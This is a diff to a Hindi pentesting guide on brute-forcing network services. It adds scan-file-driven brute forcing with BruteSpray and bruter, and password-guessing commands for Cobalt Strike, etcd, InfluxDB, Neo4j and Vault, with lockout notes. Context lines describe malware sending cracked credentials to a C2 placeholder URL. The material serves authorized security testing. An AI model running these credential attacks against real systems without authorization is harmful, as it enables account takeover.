@@ -105,6 +105,19 @@ GoBruteforcer मैलवेयर के स्कैनिंग कार्
 - **मिले हुए परिणामों को बाहर भेजें** , जैसे `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` जैसे छोटे HTTP GET बीकनों के ज़रिए (सेवा कोड: `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), और सामान्य ब्राउज़र User-Agent का दोबारा इस्तेमाल करके सामान्य ट्रैफ़िक में घुल-मिल जाएँ।
 - **phpMyAdmin स्प्रे** में `GET /index.php?lang=en` के ज़रिए लगभग 80 संभावित पथों पर ब्रूट-फोर्स किया जा सकता है। PMA संकेतकों (`pmahomme` थीम/`phpmyadmin.css`/`navigation.php`) का पता लगाएँ और प्रमाणीकरण का तरीका तय करने के लिए `codemirror.css?v=X.Y.Z` पार्स करें: `<4.9` से पुराने संस्करण GET पैरामीटर `pma_username`/`pma_password` स्वीकार करते हैं; `>=4.9` से नए संस्करण `server=1`, CSRF `token` और उन्हीं क्रेडेंशियल्स के साथ POST का इस्तेमाल करते हैं।
 
+## <span class="translation-source-anchor" id="brute-force-from-scan-files"></span>स्कैन फ़ाइलों से ब्रूट फ़ोर्स
+
+हर सेवा के लिए अलग टूल चलाने के बजाय, पोर्ट स्कैन से मिली हर सेवा की जाँच करने के लिए, [BruteSpray](https://github.com/x90skysn3k/brutespray) और [bruter](https://github.com/vflame6/bruter) Nmap (GNMAP/XML), Nessus, और Nexpose के आउटपुट पढ़ते हैं तथा खोजी गई हर सेवा के लिए मॉड्यूल चुनते हैं।<sup>[[18]](#references)[[19]](#references)</sup>
+
+```bash
+nmap -sV -oA scan 10.0.0.0/24 # writes scan.nmap, scan.gnmap and scan.xml
+
+brutespray -f scan.gnmap -u admin -p passwords.txt
+
+# Unauthenticated-access checks and vendor default credentials, then the built-in default wordlists
+bruter all -n scan.xml --defaults --vulns
+```
+
 ## <span class="translation-source-anchor" id="services"></span>सेवाएँ
 
 सेवा के नाम के वर्णक्रमानुसार क्रमबद्ध।
@@ -146,7 +159,15 @@ legba scylla --username cassandra --password wordlists/passwords.txt --target lo
 [bruter](https://github.com/vflame6/bruter)
 
 ```bash
-bruter clickhouse -u default -p passwords.txt localhost:9000
+bruter clickhouse -t localhost:9000 -u default -p passwords.txt
+```
+
+### <span class="translation-source-anchor" id="cobalt-strike-team-server"></span>Cobalt Strike टीम सर्वर
+
+ऑपरेटर एक साझा पासवर्ड से टीम सर्वर से जुड़ते हैं, इसलिए अनुमान लगाने के लिए कोई उपयोगकर्ता नाम नहीं होते: केवल पासवर्ड आज़माए जाते हैं।<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+bruter cobaltstrike -t <IP>:50050 -p passwords.txt
 ```
 
 ### CouchDB
@@ -166,6 +187,12 @@ hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/word
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 9200 http-get /
+```
+
+### etcd
+
+```bash
+bruter etcd -t <IP>:2379 -u root -p passwords.txt
 ```
 
 ### FTP
@@ -220,6 +247,15 @@ hydra -l USERNAME -P /path/to/passwords.txt -f <IP> imap -V
 hydra -S -v -l USERNAME -P /path/to/passwords.txt -s 993 -f <IP> imap -V
 nmap -sV --script imap-brute -p <PORT> <IP>
 legba imap --username user --password data/passwords.txt --target localhost:993
+```
+
+### InfluxDB
+
+अनधिकृत पहुँच और टोकन-आधारित 2.x API के लिए, [InfluxDB का पेनटेस्ट (8086/TCP)](../network-services-pentesting/8086-pentesting-influxdb.md) देखें।
+
+```bash
+# InfluxDB 1.x HTTP API (Basic authentication)
+bruter influxdb -t <IP>:8086 -u admin -p passwords.txt
 ```
 
 ### IRC
@@ -317,6 +353,14 @@ medusa -h <IP/Host> -u <username> -P <password_list> <-f | to stop medusa on fir
 
 #Legba
 legba mysql --username root --password wordlists/passwords.txt --target localhost:3306
+```
+
+### Neo4j
+
+डिफ़ॉल्ट रूप से, Neo4j 3 असफल लॉगिन प्रयासों के बाद 5 सेकंड के लिए किसी खाते को लॉक कर देता है। लॉक किए गए खाते में सही पासवर्ड डालने पर भी पहुँच नहीं मिलती, इसलिए बिना सीमा के अनुमान लगाने पर मान्य पासवर्ड छूट सकता है।<sup>[[21]](#references)</sup>
+
+```bash
+bruter neo4j -t <IP>:7687 -u neo4j -p passwords.txt
 ```
 
 ### OracleSQL
@@ -474,7 +518,7 @@ legba smb --target share.company.com --username admin --password data/passwords.
 ### SMPP
 
 ```bash
-bruter smpp -u smppclient1 -p passwords.txt localhost:2775
+bruter smpp -t localhost:2775 -u smppclient1 -p passwords.txt
 ```
 
 ### SMTP
@@ -544,6 +588,15 @@ legba telnet \
     --telnet-pass-prompt "Password: " \
     --telnet-prompt ":~$ " \
     --single-match # this option will stop the program when the first valid pair of credentials will be found, can be used with any plugin
+```
+
+### Vault (HashiCorp)
+
+Vault के उपयोगकर्ता लॉकआउट की सुविधा `userpass`, `ldap` और `approle` प्रमाणीकरण विधियों के लिए डिफ़ॉल्ट रूप से सक्षम है: 5 असफल लॉगिन के बाद उपयोगकर्ता 15 मिनट के लिए लॉक हो जाता है, और लॉक किया गया उपयोगकर्ता लॉकआउट अवधि समाप्त होने तक लॉग इन नहीं कर सकता।<sup>[[22]](#references)</sup>
+
+```bash
+# userpass auth method at its default mount
+bruter vault -t <IP>:8200 -u users.txt -p passwords.txt
 ```
 
 ### VNC
@@ -1039,5 +1092,10 @@ Windows हैश क्रैक करना
 - [14] [2.0 के बाद hate_crack में नया क्या है](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
 - [15] [hate_crack LLM गंतव्य नीति](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [bkcrack का उपयोग](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [bkcrack ज्ञात-सादा-पाठ ट्यूटोरियल](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [17] [bkcrack ज्ञात-प्लेनटेक्स्ट ट्यूटोरियल](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [18] [BruteSpray रिपॉज़िटरी और उपयोग](https://github.com/x90skysn3k/brutespray)
+- [19] [bruter रिपॉज़िटरी और उपयोग](https://github.com/vflame6/bruter)
+- [20] [Cobalt Strike उपयोगकर्ता मार्गदर्शिका: Team Server शुरू करना](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/welcome_starting-cs-team-server.htm)
+- [21] [Neo4j कॉन्फ़िगरेशन सेटिंग्स: `dbms.security.auth_max_failed_attempts` और `dbms.security.auth_lock_time`](https://neo4j.com/docs/operations-manual/current/configuration/configuration-settings/#config_dbms.security.auth_max_failed_attempts)
+- [22] [Vault उपयोगकर्ता लॉकआउट](https://developer.hashicorp.com/vault/docs/concepts/user-lockout)
 {{#include ../banners/hacktricks-training.md}}
